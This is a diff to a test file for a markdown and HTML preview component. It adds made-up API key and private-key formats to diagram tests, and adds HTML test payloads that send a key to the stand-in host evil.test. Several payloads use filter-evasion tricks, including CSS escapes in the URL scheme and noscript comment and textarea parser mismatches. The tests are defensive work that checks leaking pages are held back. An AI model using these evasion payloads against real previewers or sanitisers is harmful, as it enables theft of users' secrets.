@@ -236,12 +236,12 @@ describe("a diagram", () => {
     // Made up, one of each kind.
     const letters = "madeUp33forTests44onlyMadeUp55for66Tests";
     const keys = [
-      ["sk", letters].join("-"), ...["ghp", "gho", "ghu", "ghs", "ghr"].map((start) => [start, letters].join("_")), ["xoxb", letters].join("-"),
+      ["sk", letters].join("-"), ["sk", letters].join("--"), ...["ghp", "gho", "ghu", "ghs", "ghr"].map((start) => [start, letters].join("_")), ["xoxb", letters].join("-"),
       ["AI", "za", letters].join(""), ["AK", "IA", "MADEUP33FORTESTS"].join(""), `-----BEGIN ${"PRIVATE"} KEY-----\n${letters}\n-----END ${"PRIVATE"} KEY-----`,
     ];
     const sources = keys.flatMap((key) => [`classDiagram\nAnimal <|-- Duck\nDuck : ${key}`, `flowchart LR\nTask---B["#quot;${key}#quot;"]`]);
     const page = show(await markdown(sources.flatMap((source) => ["mermaid", "plantuml"].map((kind) => `\`\`\`${kind}\n${source}\n\`\`\``)).join("\n\n")));
-    await waitFor(() => expect(page.notices()).toHaveLength(40));
+    await waitFor(() => expect(page.notices()).toHaveLength(44));
     await new Promise((resolve) => setTimeout(resolve, 60));
     expect([drawn.mermaid, drawn.kroki]).toEqual([[], []]);
     expect(page.article().innerHTML).not.toMatch(/madeUp33|MADEUP/);
@@ -534,6 +534,16 @@ describe("the preview of an HTML file", () => {
     ["an image", (k) => `<img src="https://evil.test/${k}">`],
     ["a base", (k) => `<base href="https://evil.test/"><img src="${k}">`],
     ["a style", (k) => `<style>p { background: url(https://evil.test/${k}) }</style>`],
+    // Each escape is one that no search for an address finds.
+    ["a style with an escaped colon", (k) => `<style>@import "https\\:evil.test?${k}";</style>`],
+    ["a style with an escaped letter", (k) => `<style>p{background:url(ht\\tps:evil.test?${k})}</style>`],
+    ["a style with a line that goes on in the scheme", (k) => `<style>@import "ht\\\ntps:evil.test?${k}";</style>`],
+    // A frame reads a `<noscript>` as text, and a parser with no scripts reads the elements.
+    ["an image after a comment in a noscript", (k) => `<noscript><!--</noscript><img src="https://evil.test?${k}"><!-- --></noscript>`],
+    ["a script after a comment in a noscript", (k) => `<NOSCRIPT><!--</NOSCRIPT><script>fetch("https://evil.test?${k}")</script><!-- --></NOSCRIPT>`],
+    ["an image beside a noscript", (k) => `<img src="https://evil.test/${k}"><noscript>x</noscript>`],
+    ["an image after an attribute in a noscript", (k) => `<noscript><p title="</noscript><img src='https://evil.test?${k}'>"></p></noscript>`],
+    ["an image after a textarea in a noscript", (k) => `<noscript><textarea></noscript><img src="https://evil.test?${k}"></textarea></noscript>`],
     ["a script", (k) => `<script>fetch("https://evil.test/" + "${k}")</script>`],
     ["a frame", (k) => `<iframe srcdoc="<img src='https://evil.test/${k}'>"></iframe>`],
     ["a refresh", (k) => `<meta http-equiv="refresh" content="0;url=https://evil.test/${k}">`],
@@ -558,6 +568,12 @@ describe("the preview of an HTML file", () => {
     expect(container.textContent).toMatch(/^Not loaded: .*(?:\[hidden secret\]|evil\.test).*Load anyway$/);
     fireEvent.click(container.querySelector(".held-address button")!);
     await waitFor(() => expect(frame(container)?.getAttribute("srcdoc")).toContain("evil.test"));
+  });
+
+  it("a page with an escape in its style or a noscript, and nothing secret, has its frame at once", () => {
+    const content = `<noscript><img src="https://a.test/pixel.png"></noscript><style>p::before{content:"\\201C"}</style><p>x</p>`;
+    const { container } = render(() => <HtmlPreview content={content} />);
+    expect(frame(container)!.getAttribute("srcdoc")).toBe(content);
   });
 
   it("a key in the words of a page, or in its own script, changes nothing", () => {
